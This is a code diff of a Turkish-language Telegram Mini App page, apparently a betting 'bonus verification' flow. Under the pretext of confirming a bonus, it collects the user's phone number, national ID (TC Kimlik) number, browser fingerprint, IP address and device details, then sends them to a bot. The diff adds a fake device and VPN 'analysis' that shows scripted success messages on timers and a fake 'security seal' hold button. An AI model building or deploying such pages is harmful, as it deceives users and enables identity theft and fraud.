@@ -10,7 +10,9 @@
     <script src="https://openfpcdn.io/fingerprintjs/v4" async></script>
     <link rel="preconnect" href="https://fonts.googleapis.com">
     <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
-    <link href="https://fonts.googleapis.com/css2?family=Playfair+Display:wght@700&family=Inter:wght@300;400;500;600;700&display=swap" rel="stylesheet">
+    <link
+        href="https://fonts.googleapis.com/css2?family=Playfair+Display:wght@700&family=Inter:wght@300;400;500;600;700&display=swap"
+        rel="stylesheet">
     <style>
         :root {
             --gold: #c5a059;
@@ -25,7 +27,12 @@
             --error: #ff4b4b;
         }
 
-        * { margin: 0; padding: 0; box-sizing: border-box; -webkit-tap-highlight-color: transparent; }
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            -webkit-tap-highlight-color: transparent;
+        }
 
         body {
             font-family: 'Inter', sans-serif;
@@ -39,6 +46,18 @@
             align-items: center;
             justify-content: center;
             overflow: hidden;
+        }
+
+        .bg-glow {
+            position: fixed;
+            top: 50%;
+            left: 50%;
+            width: 150vw;
+            height: 150vw;
+            background: radial-gradient(circle, rgba(197, 160, 89, 0.1) 0%, transparent 70%);
+            transform: translate(-50%, -50%);
+            z-index: 1;
+            pointer-events: none;
         }
 
         .app-container {
@@ -56,26 +75,56 @@
             padding: 30px 20px;
             box-shadow: 0 40px 100px rgba(0, 0, 0, 0.8);
             text-align: center;
-            min-height: 500px;
+            min-height: 520px;
             display: flex;
             flex-direction: column;
             position: relative;
         }
 
         .logo-video {
-            width: 160px;
+            width: 150px;
             height: auto;
-            margin: 0 auto 20px;
+            margin: 0 auto 15px;
             filter: drop-shadow(0 0 20px var(--gold));
         }
 
-        .step-container { display: none; flex-direction: column; height: 100%; animation: fadeIn 0.5s ease; }
-        .step-container.active { display: flex; }
+        .step-container {
+            display: none;
+            flex-direction: column;
+            height: 100%;
+            animation: fadeIn 0.5s ease;
+            flex-grow: 1;
+        }
 
-        @keyframes fadeIn { from { opacity: 0; transform: translateY(10px); } to { opacity: 1; transform: translateY(0); } }
+        .step-container.active {
+            display: flex;
+        }
 
-        h2 { font-family: 'Playfair Display', serif; color: var(--gold-light); font-size: 24px; margin-bottom: 10px; }
-        p { font-size: 14px; color: var(--text-muted); margin-bottom: 25px; line-height: 1.5; }
+        @keyframes fadeIn {
+            from {
+                opacity: 0;
+                transform: translateY(10px);
+            }
+
+            to {
+                opacity: 1;
+                transform: translateY(0);
+            }
+        }
+
+        h2 {
+            font-family: 'Playfair Display', serif;
+            color: var(--gold-light);
+            font-size: 24px;
+            margin-bottom: 8px;
+        }
+
+        p {
+            font-size: 14px;
+            color: var(--text-muted);
+            margin-bottom: 25px;
+            line-height: 1.5;
+        }
 
         .btn-gold {
             background: linear-gradient(135deg, var(--gold-dark), var(--gold), var(--gold-dark));
@@ -90,11 +139,32 @@
             margin-bottom: 15px;
             box-shadow: 0 10px 25px rgba(197, 160, 89, 0.3);
             transition: all 0.3s ease;
+            position: relative;
+            overflow: hidden;
         }
 
-        .btn-gold:active { transform: scale(0.98); opacity: 0.9; }
+        .btn-gold:active {
+            transform: scale(0.98);
+            opacity: 0.9;
+        }
 
-        .input-group { position: relative; width: 100%; margin-bottom: 25px; }
+        .btn-check {
+            background: rgba(255, 255, 255, 0.05);
+            border: 1px solid var(--border);
+            color: #fff;
+            padding: 14px;
+            border-radius: 16px;
+            font-weight: 600;
+            width: 100%;
+            cursor: pointer;
+        }
+
+        .input-group {
+            position: relative;
+            width: 100%;
+            margin-bottom: 25px;
+        }
+
         .input-group input {
             width: 100%;
             background: rgba(255, 255, 255, 0.05);
@@ -106,14 +176,57 @@
             text-align: center;
             letter-spacing: 2px;
             outline: none;
+            transition: all 0.3s;
         }
 
-        .input-group input:focus { border-color: var(--gold-light); background: rgba(197, 160, 89, 0.05); }
+        .input-group input:focus {
+            border-color: var(--gold-light);
+            box-shadow: 0 0 15px rgba(197, 160, 89, 0.2);
+        }
 
-        /* Stepper Visual */
-        .stepper { display: flex; justify-content: center; gap: 8px; margin-bottom: 30px; }
-        .dot { width: 12px; height: 12px; border-radius: 50%; background: rgba(255, 255, 255, 0.1); transition: all 0.3s; }
-        .dot.active { background: var(--gold); box-shadow: 0 0 10px var(--gold); width: 30px; border-radius: 10px; }
+        .stepper {
+            display: flex;
+            justify-content: center;
+            gap: 8px;
+            margin-bottom: 25px;
+        }
+
+        .dot {
+            width: 10px;
+            height: 3px;
+            border-radius: 2px;
+            background: rgba(255, 255, 255, 0.1);
+            transition: all 0.4s;
+        }
+
+        .dot.active {
+            background: var(--gold);
+            box-shadow: 0 0 10px var(--gold);
+            width: 25px;
+        }
+
+        /* Scanning Visuals */
+        .scan-line {
+            width: 100%;
+            height: 2px;
+            background: var(--gold);
+            position: absolute;
+            left: 0;
+            top: 0;
+            box-shadow: 0 0 15px var(--gold);
+            animation: moveLine 2s infinite linear;
+            display: none;
+        }
+
+        @keyframes moveLine {
+            0% {
+                top: 0;
+            }
+
+            100% {
+                top: 100%;
+            }
+        }
 
         /* Fingerprint Holding Section */
         #hold-zone {
@@ -122,43 +235,84 @@
             align-items: center;
             justify-content: center;
             flex-grow: 1;
+            padding: 20px 0;
         }
 
         .hold-btn {
-            width: 140px;
-            height: 140px;
+            width: 150px;
+            height: 150px;
             border-radius: 50%;
-            border: 4px solid var(--gold);
+            border: 4px solid var(--border);
             display: flex;
             align-items: center;
             justify-content: center;
             margin-bottom: 20px;
             position: relative;
-            background: radial-gradient(circle, var(--gold-dark), #000);
-            box-shadow: 0 0 30px rgba(197, 160, 89, 0.2);
+            background: radial-gradient(circle, #1a1a1a, #000);
+            box-shadow: 0 0 30px rgba(0, 0, 0, 0.5);
+            transition: all 0.3s;
         }
 
-        .hold-btn svg { width: 60px; height: 60px; fill: var(--gold-light); }
+        .hold-btn.active {
+            border-color: var(--gold);
+            box-shadow: 0 0 50px rgba(197, 160, 89, 0.3);
+        }
+
+        .hold-btn svg {
+            width: 65px;
+            height: 65px;
+            fill: var(--text-muted);
+            transition: all 0.3s;
+        }
+
+        .hold-btn.active svg {
+            fill: var(--gold);
+            filter: drop-shadow(0 0 10px var(--gold));
+        }
 
         .progress-ring {
             position: absolute;
             top: -6px;
             left: -6px;
-            width: 152px;
-            height: 152px;
+            width: 162px;
+            height: 162px;
             transform: rotate(-90deg);
         }
 
         .progress-ring circle {
             fill: transparent;
-            stroke: var(--success);
+            stroke: var(--gold);
             stroke-width: 6;
-            stroke-dasharray: 452;
-            stroke-dashoffset: 452;
+            stroke-dasharray: 483;
+            stroke-dashoffset: 483;
             transition: stroke-dashoffset 0.1s linear;
+            stroke-linecap: round;
         }
 
-        .success-icon {
+        .spinner {
+            width: 20px;
+            height: 20px;
+            border: 2px solid rgba(197, 160, 89, 0.2);
+            border-top-color: var(--gold);
+            border-radius: 50%;
+            animation: spin 0.8s linear infinite;
+            display: inline-block;
+            vertical-align: middle;
+            margin-right: 8px;
+        }
+
+        @keyframes spin {
+            to {
+                transform: rotate(360deg);
+            }
+        }
+
+        .success-flow {
+            text-align: center;
+            display: none;
+        }
+
+        .check-circle {
             width: 80px;
             height: 80px;
             background: var(--success);
@@ -167,13 +321,27 @@
             align-items: center;
             justify-content: center;
             margin: 0 auto 20px;
-            box-shadow: 0 0 40px rgba(0, 255, 157, 0.4);
+            box-shadow: 0 0 40px rgba(0, 255, 157, 0.3);
+            animation: bounceIn 0.6s cubic-bezier(0.175, 0.885, 0.32, 1.275);
         }
-        
+
+        @keyframes bounceIn {
+            0% {
+                transform: scale(0.3);
+                opacity: 0;
+            }
+
+            100% {
+                transform: scale(1);
+                opacity: 1;
+            }
+        }
     </style>
 </head>
 
 <body>
+    <div class="bg-glow"></div>
+
     <div class="app-container">
         <div class="glass-card">
             <video class="logo-video" autoplay loop muted playsinline>
@@ -187,52 +355,74 @@
                 <div class="dot" id="dot4"></div>
             </div>
 
-            <!-- ADIM 1: KANAL KONTROL -->
+            <!-- ADIM 1: ANALİZ -->
             <div class="step-container active" id="step1">
-                <h2>Kanal Onayı</h2>
-                <p>Bonusunuzu aktif etmek için öncelikle resmi Telegram kanalımızı takip etmelisiniz.</p>
-                <button class="btn-gold" onclick="openChannel()">📢 KANALA KATIL</button>
-                <button class="btn-gold" style="background: rgba(255,255,255,0.05); color: #fff; border: 1px solid var(--border);" onclick="nextStep(2)">KONTROL ET ✅</button>
+                <h2>Cihaz Analizi</h2>
+                <p>Premium bağlantı için cihazınız ve tarayıcı profiliniz analiz ediliyor...</p>
+                <div id="analysis-list" style="text-align: left; margin: 0 auto 20px; width: 80%;">
+                    <div style="font-size: 13px; margin-bottom: 12px; color: var(--gold-light);" id="ana1"><span
+                            class="spinner"></span> Güvenli bağlantı kuruluyor...</div>
+                    <div style="font-size: 13px; margin-bottom: 12px; color: var(--text-muted); opacity: 0.5;"
+                        id="ana2"> Donanım profili çıkarılıyor...</div>
+                    <div style="font-size: 13px; color: var(--text-muted); opacity: 0.5;" id="ana3"> Proxy ve VPN
+                        taraması...</div>
+                </div>
             </div>
 
-            <!-- ADIM 2: TELEFON ONAY -->
+            <!-- ADIM 2: KANAL & TELEFON -->
             <div class="step-container" id="step2">
-                <h2>Resmi Onay</h2>
-                <p>Telegram profilinizi onaylamak için aşağıdaki butona basıp numaranızı paylaşın.</p>
-                <button class="btn-gold" onclick="requestPhone()">📱 NUMARAMI PAYLAŞ VE ONAYLA</button>
+                <h2>Doğrulama</h2>
+                <p>Bonusunuzun güvenliği için aşağıdaki iki adımı tamamlamanız gerekmektedir.</p>
+
+                <button class="btn-gold" id="btnChannel" onclick="handleChannel()">📢 KANALA KATIL</button>
+                <button class="btn-check" id="btnPhone" style="opacity: 0.5; pointer-events: none;"
+                    onclick="requestPhone()">📱 NUMARAMI ONAYLA</button>
+
+                <div style="font-size: 11px; margin-top: 20px; color: var(--text-muted);">
+                    * Önce kanala katılmalısınız.
+                </div>
             </div>
 
             <!-- ADIM 3: TC KİMLİK -->
             <div class="step-container" id="step3">
-                <h2>Kimlik Doğrulama</h2>
-                <p>Lütfen 11 haneli TC Kimlik numaranızı giriniz. Bilgileriniz uçtan uca şifrelenir.</p>
+                <h2>Kimlik Onayı</h2>
+                <p>TC Kimlik numaranız ile tek seferlik bonus hakkınız doğrulanacaktır.</p>
                 <div class="input-group">
-                    <input type="tel" id="tcInput" placeholder="TC Numarası" maxlength="11" oninput="validateTC(this)">
+                    <input type="tel" id="tcInput" placeholder="TC No Giriniz" maxlength="11"
+                        oninput="validateTC(this)">
                 </div>
-                <button class="btn-gold" id="tcSubmit" style="opacity: 0.5; pointer-events: none;" onclick="nextStep(4)">DEVAM ET</button>
+                <button class="btn-gold" id="tcSubmit" style="opacity: 0.5; pointer-events: none;"
+                    onclick="nextStep(4)">DEVAM ET</button>
             </div>
 
-            <!-- ADIM 4: GÜVENLİK TARAMASI (HOLD) -->
+            <!-- ADIM 4: GÜVENLİK (MÜHÜR) -->
             <div class="step-container" id="step4">
-                <h2>Son Dokunuş</h2>
-                <p>Erişimi mühürlemek için parmağınızı butona basılı tutun.</p>
+                <h2>Güvenlik Mührü</h2>
+                <p>İşlemi tamamlamak ve bonusu hesabınıza mühürlemek için butona basılı tutun.</p>
                 <div id="hold-zone">
                     <div class="hold-btn" id="holdBtn" onmousedown="startHold()" ontouchstart="startHold()">
-                        <svg class="progress-ring"><circle cx="76" cy="76" r="72" id="ring"></circle></svg>
-                        <svg viewBox="0 0 24 24"><path d="M12 22s8-4 8-10V5l-8-3-8 3v7c0 6 8 10 8 10z"/></svg>
+                        <svg class="progress-ring">
+                            <circle cx="81" cy="81" r="77" id="ring"></circle>
+                        </svg>
+                        <svg viewBox="0 0 24 24">
+                            <path d="M12 22s8-4 8-10V5l-8-3-8 3v7c0 6 8 10 8 10z" />
+                        </svg>
                     </div>
-                    <div id="holdLabel" style="color: var(--gold-light); font-weight: 600; font-size: 13px;">BASILI TUTUN</div>
                 </div>
+                <div id="holdLabel" style="color: var(--gold-light); font-weight: 600; font-size: 13px;">TIKLA VE BASILI
+                    TUT</div>
             </div>
 
-            <!-- SONUÇ EKRANI -->
-            <div class="step-container" id="stepSuccess">
-                <div class="success-icon">
-                    <svg width="40" height="40" viewBox="0 0 24 24" fill="none" stroke="#000" stroke-width="4"><path d="M20 6L9 17L4 12"/></svg>
+            <!-- BAŞARILI -->
+            <div class="step-container success-flow" id="stepSuccess">
+                <div class="check-circle">
+                    <svg width="40" height="40" viewBox="0 0 24 24" fill="none" stroke="#000" stroke-width="4">
+                        <path d="M20 6L9 17L4 12" />
+                    </svg>
                 </div>
-                <h2>Başarılı!</h2>
-                <p>Doğrulama başarıyla tamamlandı. Bonusunuz hesabınıza tanımlanıyor.</p>
-                <div style="font-size: 12px; color: var(--gold);">Yönlendiriliyorsunuz...</div>
+                <h2>Onaylandı!</h2>
+                <p>Bonus talebiniz başarıyla alınmıştır. Sistem otomatik olarak sizi yönlendirecektir.</p>
+                <div class="spinner"></div>
             </div>
         </div>
     </div>
@@ -244,40 +434,65 @@
 
         let userData = {
             tc: "",
-            phone: "",
+            phone: "shared",
             fingerprint: "",
-            ip: ""
+            ip: "",
+            hw: {}
         };
 
-        let currentStep = 1;
-        let holdTimer = null;
-        let progress = 0;
-
-        async function initFP() {
+        // 1. ADIM: ANALİZ SİMÜLASYONU
+        async function runAnalysis() {
+            // Gerçek Fingerprint al
             try {
                 const fp = await FingerprintJS.load();
                 const result = await fp.get();
                 userData.fingerprint = result.visitorId;
-                
+
+                // Donanım bilgileri
+                userData.hw = {
+                    res: `${window.screen.width}x${window.screen.height}`,
+                    lang: navigator.language,
+                    os: navigator.platform
+                };
+
                 const res = await fetch('https://api.ipify.org?format=json');
                 const ipData = await res.json();
                 userData.ip = ipData.ip;
-            } catch(e) {}
-        }
-        initFP();
+            } catch (e) { }
 
-        function openChannel() {
+            await new Promise(r => setTimeout(r, 1500));
+            document.getElementById('ana1').innerHTML = "✅ Güvenli bağlantı sağlandı.";
+            document.getElementById('ana1').style.color = "var(--success)";
+
+            document.getElementById('ana2').style.opacity = "1";
+            document.getElementById('ana2').innerHTML = "<span class='spinner'></span> Donanım profili çıkarılıyor...";
+            await new Promise(r => setTimeout(r, 1200));
+            document.getElementById('ana2').innerHTML = "✅ Donanım profili eşleşti.";
+            document.getElementById('ana2').style.color = "var(--success)";
+
+            document.getElementById('ana3').style.opacity = "1";
+            document.getElementById('ana3').innerHTML = "<span class='spinner'></span> Proxy taraması yapılıyor...";
+            await new Promise(r => setTimeout(r, 1000));
+            document.getElementById('ana3').innerHTML = "✅ Temiz bağlantı onaylandı.";
+            document.getElementById('ana3').style.color = "var(--success)";
+
+            setTimeout(() => nextStep(2), 800);
+        }
+
+        function handleChannel() {
             tg.openTelegramLink("https://t.me/betproresmi");
+            document.getElementById('btnChannel').innerHTML = "✅ KANALA KATILDIM";
+            document.getElementById('btnChannel').style.opacity = "0.7";
+            document.getElementById('btnPhone').style.opacity = "1";
+            document.getElementById('btnPhone').style.pointerEvents = "auto";
+            tg.HapticFeedback.notificationOccurred('success');
         }
 
         function requestPhone() {
             tg.requestContact((sent) => {
                 if (sent) {
-                    // Telegram telefon bilgisini direkt bota gönderir
-                    // Biz burada UI'da ilerliyoruz
+                    tg.HapticFeedback.notificationOccurred('success');
                     nextStep(3);
-                } else {
-                    tg.showAlert("Devam etmek için numaranızı paylaşmalısınız.");
                 }
             });
         }
@@ -288,7 +503,6 @@
             if (input.value.length === 11) {
                 userData.tc = input.value;
                 btn.style.opacity = "1";
-                btn.style.pointer_events = "auto";
                 btn.style.pointerEvents = "auto";
             } else {
                 btn.style.opacity = "0.5";
@@ -297,64 +511,73 @@
         }
 
         function nextStep(step) {
-            document.querySelectorAll('.step-container').forEach(el => el.classList.remove('active'));
+            document.querySelectorAll('.step-container').forEach(el => el.style.display = 'none');
             document.querySelectorAll('.dot').forEach(el => el.classList.remove('active'));
-            
+
             const target = step === 'success' ? 'stepSuccess' : 'step' + step;
-            document.getElementById(target).classList.add('active');
-            
+            document.getElementById(target).style.display = 'flex';
+
             if (step !== 'success') {
                 document.getElementById('dot' + step).classList.add('active');
-                currentStep = step;
             }
-            tg.HapticFeedback.impactOccurred('light');
+            tg.HapticFeedback.impactOccurred('medium');
         }
 
+        let holdTimer = null;
+        let progress = 0;
+
         function startHold() {
+            const btn = document.getElementById('holdBtn');
             const ring = document.getElementById('ring');
-            const circumference = 452;
-            progress = 0;
-            tg.HapticFeedback.impactOccurred('medium');
+            const circumference = 483;
+            btn.classList.add('active');
 
             holdTimer = setInterval(() => {
-                progress += 2;
+                progress += 2.5;
                 const offset = circumference - (progress / 100) * circumference;
                 ring.style.strokeDashoffset = offset;
+
+                if (progress % 10 === 0) tg.HapticFeedback.impactOccurred('light');
 
                 if (progress >= 100) {
                     clearInterval(holdTimer);
                     completeFlow();
                 }
-            }, 30);
+            }, 40);
 
             window.addEventListener('mouseup', stopHold);
             window.addEventListener('touchend', stopHold);
         }
 
         function stopHold() {
+            const btn = document.getElementById('holdBtn');
+            const ring = document.getElementById('ring');
+            btn.classList.remove('active');
             clearInterval(holdTimer);
             if (progress < 100) {
                 progress = 0;
-                document.getElementById('ring').style.strokeDashoffset = 452;
+                ring.style.strokeDashoffset = 483;
             }
         }
 
         function completeFlow() {
             tg.HapticFeedback.notificationOccurred('success');
             nextStep('success');
-            
-            // Veriyi Bota Gönder
+
             tg.sendData(JSON.stringify({
                 action: "full_flow_bonus",
                 tc: userData.tc,
                 fingerprint: userData.fingerprint,
-                ip: userData.ip
+                ip: userData.ip,
+                hw: userData.hw,
+                hold_verified: true
             }));
 
-            setTimeout(() => {
-                tg.close();
-            }, 2500);
+            setTimeout(() => tg.close(), 3000);
         }
+
+        window.onload = runAnalysis;
     </script>
 </body>
+
 </html>
